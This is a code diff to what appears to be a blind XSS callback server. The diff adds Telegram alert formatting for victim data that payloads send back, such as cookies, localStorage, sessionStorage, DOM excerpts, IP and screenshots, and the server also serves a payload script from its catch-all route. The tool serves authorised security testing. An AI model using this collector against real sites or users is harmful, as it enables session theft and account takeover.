@@ -75,6 +75,54 @@ function generate_message_alert(body) {
   return alert;
 }
 
+function telegramFieldLabel(key) {
+  const labels = {
+    Cookies: "🍪 Cookies",
+    Referrer: "↩️ Referrer",
+    "User-Agent": "🧭 User-Agent",
+    "Browser Time": "🕒 Browser Time",
+    Origin: "🌐 Origin",
+    DOM: "🧩 DOM",
+    localStorage: "💾 localStorage",
+    sessionStorage: "🗄️ sessionStorage",
+    "Remote IP": "🌍 Remote IP",
+    "Screenshot URL": "📸 Screenshot",
+  };
+  return labels[key] || "• " + key;
+}
+
+function generate_telegram_xss_alert(body) {
+  const location = String(body.Location || "").trim();
+  let alert = "🔥 XSS Report Notify 🔥\n\n";
+  if (location) alert += "🔗 " + location + "\n\n";
+  alert += "----------------------------------\n";
+  if (location) alert += "📌 URI : " + location + "\n";
+  for (const k of Object.keys(body)) {
+    if (k === "Location" || k === "Screenshot") continue;
+    let value = body[k] === undefined || body[k] === null ? "" : String(body[k]).trim();
+    if (k === "Screenshot URL" && !value) continue;
+    if (k === "DOM") value = value.slice(0, 800);
+    if (k === "localStorage" || k === "sessionStorage") value = value.slice(0, 300);
+    if (k === "Cookies") value = value.slice(0, 500);
+    alert += telegramFieldLabel(k) + " : " + (value || "None") + "\n";
+  }
+  alert += "----------------------------------\n";
+  return alert;
+}
+
+function generate_telegram_callback_alert(headers, data, url) {
+  const link = "https://" + (headers.host || "xless") + url;
+  let alert = "🔥 Xless Callback 🔥\n\n🔗 " + link + "\n";
+  alert += "----------------------------------\n";
+  alert += "📌 URI : " + url + "\n";
+  alert += "🌍 Remote IP : " + (data["Remote IP"] || "None") + "\n";
+  for (const key of Object.keys(headers)) {
+    alert += "• " + key + " : " + headers[key] + "\n";
+  }
+  alert += "----------------------------------\n";
+  return alert;
+}
+
 function sendTelegramMessage(alert) {
   const body = new URLSearchParams({
     chat_id: telegram_chat_id,
@@ -116,7 +164,7 @@ function notifyTelegram(alert, screenshot) {
   sendTelegramScreenshot(screenshot);
 }
 
-function notifyAlert(alert, data, screenshot) {
+function notifyAlert(alert, data, screenshot, telegramAlert) {
   let sent = false;
   if (slack_incoming_webhook) {
     sent = true;
@@ -128,7 +176,7 @@ function notifyAlert(alert, data, screenshot) {
   }
   if (telegram_bot_token && telegram_chat_id) {
     sent = true;
-    notifyTelegram(alert, screenshot);
+    notifyTelegram(telegramAlert || alert, screenshot);
   }
   if (!sent) {
     console.log("Xless notification (no Slack/Telegram env configured):\n" + alert);
@@ -179,13 +227,14 @@ app.get("/examples", (req, res) => {
 app.all("/message", (req, res) => {
   var message = req.query.text || req.body.text;
   const alert = generate_message_alert(message);
+  const telegramAlert = "🔥 Xless Message 🔥\n\n📌 Message : " + (message || "None") + "\n";
   data = {
     form: {
       payload: JSON.stringify({ username: "XLess", mrkdwn: true, text: alert }),
     },
   };
 
-  notifyAlert(alert, data);
+  notifyAlert(alert, data, "", telegramAlert);
   res.send("ok\n");
   res.end();
 });
@@ -220,6 +269,7 @@ app.post("/c", async (req, res) => {
   // Now handle the regular Slack alert
   data["Remote IP"] =
     req.headers["x-forwarded-for"] || req.connection.remoteAddress;
+  const telegramAlert = generate_telegram_xss_alert(data);
   const alert = generate_blind_xss_alert(data);
   data = {
     form: {
@@ -227,7 +277,7 @@ app.post("/c", async (req, res) => {
     },
   };
 
-  notifyAlert(alert, data, screenshot);
+  notifyAlert(alert, data, screenshot, telegramAlert);
   res.send("ok\n");
   res.end();
 });
@@ -280,13 +330,14 @@ app.all("/*", (req, res) => {
   data["Remote IP"] =
     req.headers["x-forwarded-for"] || req.connection.remoteAddress;
   const alert = generate_callback_alert(headers, data, req.url);
+  const telegramAlert = generate_telegram_callback_alert(headers, data, req.url);
   data = {
     form: {
       payload: JSON.stringify({ username: "XLess", mrkdwn: true, text: alert }),
     },
   };
 
-  notifyAlert(alert, data);
+  notifyAlert(alert, data, "", telegramAlert);
   res.sendFile(path.join(__dirname + "/payload.js"));
 });
 
